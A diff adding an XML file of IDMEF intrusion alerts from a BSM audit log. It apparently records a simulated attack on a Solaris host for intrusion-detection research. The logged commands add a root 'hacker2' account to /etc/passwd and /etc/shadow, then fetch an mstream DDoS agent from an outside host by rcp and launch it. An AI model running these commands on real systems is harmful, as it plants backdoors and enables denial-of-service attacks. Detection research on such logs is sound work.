@@ -1,0 +1,495 @@
+<xml>
+<IDMEF-Message version="0.1">
+<Alert alertid="0" impact="unknown" version="1">
+<Time>
+	<date>Tue 07 Mar 2000</date>
+	<time>10:34:57 AM EST  + 368371437 msec</time>
+</Time>
+<Analyzer ident="audit_bsm_pascal">
+	<name>audit_bsm_pascal</name>
+</Analyzer>
+<Source>
+	<Node>
+		<name>0.0.0.0</name>
+	</Node>
+</Source>
+<Target>
+	<Node>
+		<name>pascal.eyrie.af.mil</name>
+	</Node>
+</Target>
+<Process>
+	<name>sh</name>
+	<pid>2783</pid>
+	<path>/usr/bin/sh</path>
+	<Arguments>,3,/bin/sh,-c,echo hacker2:x:0:0:hacker2:/tmp:/bin/sh >> /etc/passwd</Arguments>
+</Process>
+</Alert>
+</IDMEF-Message>
+
+
+<IDMEF-Message version="0.1">
+<Alert alertid="1" impact="unknown" version="1">
+<Time>
+	<date>Tue 07 Mar 2000</date>
+	<time>10:34:59 AM EST  + 408647953 msec</time>
+</Time>
+<Analyzer ident="audit_bsm_pascal">
+	<name>audit_bsm_pascal</name>
+</Analyzer>
+<Source>
+	<Node>
+		<name>0.0.0.0</name>
+	</Node>
+</Source>
+<Target>
+	<Node>
+		<name>pascal.eyrie.af.mil</name>
+	</Node>
+</Target>
+<Process>
+	<name>sh</name>
+	<pid>2785</pid>
+	<path>/usr/bin/sh</path>
+	<Arguments>,3,/bin/sh,-c,echo hacker2:x1waS7wV2OF1c:10976:::::: >> /etc/shadow</Arguments>
+</Process>
+</Alert>
+</IDMEF-Message>
+
+
+<IDMEF-Message version="0.1">
+<Alert alertid="2" impact="unknown" version="1">
+<Time>
+	<date>Tue 07 Mar 2000</date>
+	<time>10:35:01 AM EST  + 558917501 msec</time>
+</Time>
+<Analyzer ident="audit_bsm_pascal">
+	<name>audit_bsm_pascal</name>
+</Analyzer>
+<Source>
+	<Node>
+		<name>ppp5-213.iawhk.com</name>
+	</Node>
+</Source>
+<Target>
+	<Node>
+		<name>pascal.eyrie.af.mil</name>
+	</Node>
+</Target>
+<Process>
+	<name>sh</name>
+	<pid>2789</pid>
+	<path>/usr/bin/sh</path>
+	<Arguments>,1,-sh</Arguments>
+</Process>
+</Alert>
+</IDMEF-Message>
+
+
+<IDMEF-Message version="0.1">
+<Alert alertid="3" impact="unknown" version="1">
+<Time>
+	<date>Tue 07 Mar 2000</date>
+	<time>10:35:01 AM EST  + 578918838 msec</time>
+</Time>
+<Analyzer ident="audit_bsm_pascal">
+	<name>audit_bsm_pascal</name>
+</Analyzer>
+<Source>
+	<Node>
+		<name>ppp5-213.iawhk.com</name>
+	</Node>
+</Source>
+<Target>
+	<Node>
+		<name>pascal.eyrie.af.mil</name>
+	</Node>
+</Target>
+<Process>
+	<name>i386</name>
+	<pid>2790</pid>
+	<path>/usr/bin/i386</path>
+	<Arguments>,1,/bin/i386</Arguments>
+</Process>
+</Alert>
+</IDMEF-Message>
+
+
+<IDMEF-Message version="0.1">
+<Alert alertid="4" impact="unknown" version="1">
+<Time>
+	<date>Tue 07 Mar 2000</date>
+	<time>10:35:01 AM EST  + 598920749 msec</time>
+</Time>
+<Analyzer ident="audit_bsm_pascal">
+	<name>audit_bsm_pascal</name>
+</Analyzer>
+<Source>
+	<Node>
+		<name>ppp5-213.iawhk.com</name>
+	</Node>
+</Source>
+<Target>
+	<Node>
+		<name>pascal.eyrie.af.mil</name>
+	</Node>
+</Target>
+<Process>
+	<name>quota</name>
+	<pid>2791</pid>
+	<path>/usr/lib/fs/ufs/quota</path>
+	<Arguments>,1,/usr/sbin/quota</Arguments>
+</Process>
+</Alert>
+</IDMEF-Message>
+
+
+<IDMEF-Message version="0.1">
+<Alert alertid="5" impact="unknown" version="1">
+<Time>
+	<date>Tue 07 Mar 2000</date>
+	<time>10:35:01 AM EST  + 648924952 msec</time>
+</Time>
+<Analyzer ident="audit_bsm_pascal">
+	<name>audit_bsm_pascal</name>
+</Analyzer>
+<Source>
+	<Node>
+		<name>ppp5-213.iawhk.com</name>
+	</Node>
+</Source>
+<Target>
+	<Node>
+		<name>pascal.eyrie.af.mil</name>
+	</Node>
+</Target>
+<Process>
+	<name>cat</name>
+	<pid>2792</pid>
+	<path>/usr/bin/cat</path>
+	<Arguments>,3,/bin/cat,-s,/etc/motd</Arguments>
+</Process>
+</Alert>
+</IDMEF-Message>
+
+
+<IDMEF-Message version="0.1">
+<Alert alertid="6" impact="unknown" version="1">
+<Time>
+	<date>Tue 07 Mar 2000</date>
+	<time>10:35:01 AM EST  + 668924851 msec</time>
+</Time>
+<Analyzer ident="audit_bsm_pascal">
+	<name>audit_bsm_pascal</name>
+</Analyzer>
+<Source>
+	<Node>
+		<name>ppp5-213.iawhk.com</name>
+	</Node>
+</Source>
+<Target>
+	<Node>
+		<name>pascal.eyrie.af.mil</name>
+	</Node>
+</Target>
+<Process>
+	<name>mail</name>
+	<pid>2793</pid>
+	<path>/usr/bin/mail</path>
+	<Arguments>,2,/bin/mail,-E</Arguments>
+</Process>
+</Alert>
+</IDMEF-Message>
+
+
+<IDMEF-Message version="0.1">
+<Alert alertid="7" impact="unknown" version="1">
+<Time>
+	<date>Tue 07 Mar 2000</date>
+	<time>10:50:38 AM EST  + 62101204 msec</time>
+</Time>
+<Analyzer ident="audit_bsm_pascal">
+	<name>audit_bsm_pascal</name>
+</Analyzer>
+<Source>
+	<Node>
+		<name>ppp5-213.iawhk.com</name>
+	</Node>
+</Source>
+<Target>
+	<Node>
+		<name>pascal.eyrie.af.mil</name>
+	</Node>
+</Target>
+<Process>
+	<name>sh</name>
+	<pid>2849</pid>
+	<path>/usr/bin/sh</path>
+	<Arguments>,1,-sh</Arguments>
+</Process>
+</Alert>
+</IDMEF-Message>
+
+
+<IDMEF-Message version="0.1">
+<Alert alertid="8" impact="unknown" version="1">
+<Time>
+	<date>Tue 07 Mar 2000</date>
+	<time>10:50:38 AM EST  + 82104265 msec</time>
+</Time>
+<Analyzer ident="audit_bsm_pascal">
+	<name>audit_bsm_pascal</name>
+</Analyzer>
+<Source>
+	<Node>
+		<name>ppp5-213.iawhk.com</name>
+	</Node>
+</Source>
+<Target>
+	<Node>
+		<name>pascal.eyrie.af.mil</name>
+	</Node>
+</Target>
+<Process>
+	<name>i386</name>
+	<pid>2850</pid>
+	<path>/usr/bin/i386</path>
+	<Arguments>,1,/bin/i386</Arguments>
+</Process>
+</Alert>
+</IDMEF-Message>
+
+
+<IDMEF-Message version="0.1">
+<Alert alertid="9" impact="unknown" version="1">
+<Time>
+	<date>Tue 07 Mar 2000</date>
+	<time>10:50:38 AM EST  + 122103584 msec</time>
+</Time>
+<Analyzer ident="audit_bsm_pascal">
+	<name>audit_bsm_pascal</name>
+</Analyzer>
+<Source>
+	<Node>
+		<name>ppp5-213.iawhk.com</name>
+	</Node>
+</Source>
+<Target>
+	<Node>
+		<name>pascal.eyrie.af.mil</name>
+	</Node>
+</Target>
+<Process>
+	<name>quota</name>
+	<pid>2851</pid>
+	<path>/usr/lib/fs/ufs/quota</path>
+	<Arguments>,1,/usr/sbin/quota</Arguments>
+</Process>
+</Alert>
+</IDMEF-Message>
+
+
+<IDMEF-Message version="0.1">
+<Alert alertid="10" impact="unknown" version="1">
+<Time>
+	<date>Tue 07 Mar 2000</date>
+	<time>10:50:38 AM EST  + 152106163 msec</time>
+</Time>
+<Analyzer ident="audit_bsm_pascal">
+	<name>audit_bsm_pascal</name>
+</Analyzer>
+<Source>
+	<Node>
+		<name>ppp5-213.iawhk.com</name>
+	</Node>
+</Source>
+<Target>
+	<Node>
+		<name>pascal.eyrie.af.mil</name>
+	</Node>
+</Target>
+<Process>
+	<name>cat</name>
+	<pid>2852</pid>
+	<path>/usr/bin/cat</path>
+	<Arguments>,3,/bin/cat,-s,/etc/motd</Arguments>
+</Process>
+</Alert>
+</IDMEF-Message>
+
+
+<IDMEF-Message version="0.1">
+<Alert alertid="11" impact="unknown" version="1">
+<Time>
+	<date>Tue 07 Mar 2000</date>
+	<time>10:50:38 AM EST  + 172104529 msec</time>
+</Time>
+<Analyzer ident="audit_bsm_pascal">
+	<name>audit_bsm_pascal</name>
+</Analyzer>
+<Source>
+	<Node>
+		<name>ppp5-213.iawhk.com</name>
+	</Node>
+</Source>
+<Target>
+	<Node>
+		<name>pascal.eyrie.af.mil</name>
+	</Node>
+</Target>
+<Process>
+	<name>mail</name>
+	<pid>2853</pid>
+	<path>/usr/bin/mail</path>
+	<Arguments>,2,/bin/mail,-E</Arguments>
+</Process>
+</Alert>
+</IDMEF-Message>
+
+
+<IDMEF-Message version="0.1">
+<Alert alertid="12" impact="unknown" version="1">
+<Time>
+	<date>Tue 07 Mar 2000</date>
+	<time>10:50:38 AM EST  + 202103372 msec</time>
+</Time>
+<Analyzer ident="audit_bsm_pascal">
+	<name>audit_bsm_pascal</name>
+</Analyzer>
+<Source>
+	<Node>
+		<name>ppp5-213.iawhk.com</name>
+	</Node>
+</Source>
+<Target>
+	<Node>
+		<name>pascal.eyrie.af.mil</name>
+	</Node>
+</Target>
+<Process>
+	<name>mkdir</name>
+	<pid>2854</pid>
+	<path>/usr/bin/mkdir</path>
+	<Arguments>,2,mkdir,/tmp/.mstream</Arguments>
+</Process>
+</Alert>
+</IDMEF-Message>
+
+
+<IDMEF-Message version="0.1">
+<Alert alertid="13" impact="unknown" version="1">
+<Time>
+	<date>Tue 07 Mar 2000</date>
+	<time>10:50:38 AM EST  + 242099051 msec</time>
+</Time>
+<Analyzer ident="audit_bsm_pascal">
+	<name>audit_bsm_pascal</name>
+</Analyzer>
+<Source>
+	<Node>
+		<name>ppp5-213.iawhk.com</name>
+	</Node>
+</Source>
+<Target>
+	<Node>
+		<name>pascal.eyrie.af.mil</name>
+	</Node>
+</Target>
+<Process>
+	<name>rcp</name>
+	<pid>2855</pid>
+	<path>/usr/bin/rcp</path>
+	<Arguments>,3,rcp,root@202.77.162.213:/.sim/home/jhaines/ATTACKS/mstream/solaris/server-sol,.</Arguments>
+</Process>
+</Alert>
+</IDMEF-Message>
+
+
+<IDMEF-Message version="0.1">
+<Alert alertid="14" impact="unknown" version="1">
+<Time>
+	<date>Tue 07 Mar 2000</date>
+	<time>10:50:38 AM EST  + 792097858 msec</time>
+</Time>
+<Analyzer ident="audit_bsm_pascal">
+	<name>audit_bsm_pascal</name>
+</Analyzer>
+<Source>
+	<Node>
+		<name>ppp5-213.iawhk.com</name>
+	</Node>
+</Source>
+<Target>
+	<Node>
+		<name>pascal.eyrie.af.mil</name>
+	</Node>
+</Target>
+<Process>
+	<name>chmod</name>
+	<pid>2856</pid>
+	<path>/usr/bin/chmod</path>
+	<Arguments>,3,chmod,755,server-sol</Arguments>
+</Process>
+</Alert>
+</IDMEF-Message>
+
+
+<IDMEF-Message version="0.1">
+<Alert alertid="15" impact="unknown" version="1">
+<Time>
+	<date>Tue 07 Mar 2000</date>
+	<time>10:50:53 AM EST  + 994220140 msec</time>
+</Time>
+<Analyzer ident="audit_bsm_pascal">
+	<name>audit_bsm_pascal</name>
+</Analyzer>
+<Source>
+	<Node>
+		<name>ppp5-213.iawhk.com</name>
+	</Node>
+</Source>
+<Target>
+	<Node>
+		<name>pascal.eyrie.af.mil</name>
+	</Node>
+</Target>
+<Process>
+	<name>sh</name>
+	<pid>2858</pid>
+	<path>/usr/bin/sh</path>
+	<Arguments>,3,sh,-c,/tmp/.mstream/server-sol 172.16.115.20</Arguments>
+</Process>
+</Alert>
+</IDMEF-Message>
+
+
+<IDMEF-Message version="0.1">
+<Alert alertid="16" impact="unknown" version="1">
+<Time>
+	<date>Tue 07 Mar 2000</date>
+	<time>10:50:54 AM EST  + 14222721 msec</time>
+</Time>
+<Analyzer ident="audit_bsm_pascal">
+	<name>audit_bsm_pascal</name>
+</Analyzer>
+<Source>
+	<Node>
+		<name>ppp5-213.iawhk.com</name>
+	</Node>
+</Source>
+<Target>
+	<Node>
+		<name>pascal.eyrie.af.mil</name>
+	</Node>
+</Target>
+<Process>
+	<name>server-sol</name>
+	<pid>2859</pid>
+	<path>/tmp/.mstream/server-sol</path>
+	<Arguments>,2,/tmp/.mstream/server-sol,172.16.115.20</Arguments>
+</Process>
+</Alert>
+</IDMEF-Message>
+
+
+</xml>
